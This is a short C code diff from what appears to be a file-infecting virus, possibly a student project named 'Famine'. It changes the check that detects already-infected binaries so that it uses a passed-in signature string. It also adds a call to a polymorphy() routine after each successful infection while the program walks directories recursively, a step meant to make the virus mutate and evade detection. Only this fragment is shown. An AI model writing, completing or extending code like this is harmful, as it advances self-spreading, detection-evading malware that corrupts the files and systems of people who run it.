@@ -45,7 +45,7 @@ static bool already_infected(t_binary *binary, const char *signature)
             return false;
     }
     
-    if(!memmem(binary->buffer, binary->file_size, famine, strlen(famine)))
+    if(!memmem(binary->buffer, binary->file_size, signature, strlen(signature)))
         return false;
     return true;
 }
@@ -131,6 +131,10 @@ int file_handler(char *path, bool recursive)
                 free_binary(binary);
                 free(full_path);
                 full_path = NULL;
+                if (ret == 0)
+                {
+                    polymorphy();
+                }
             }
         }
         closedir(tmp);
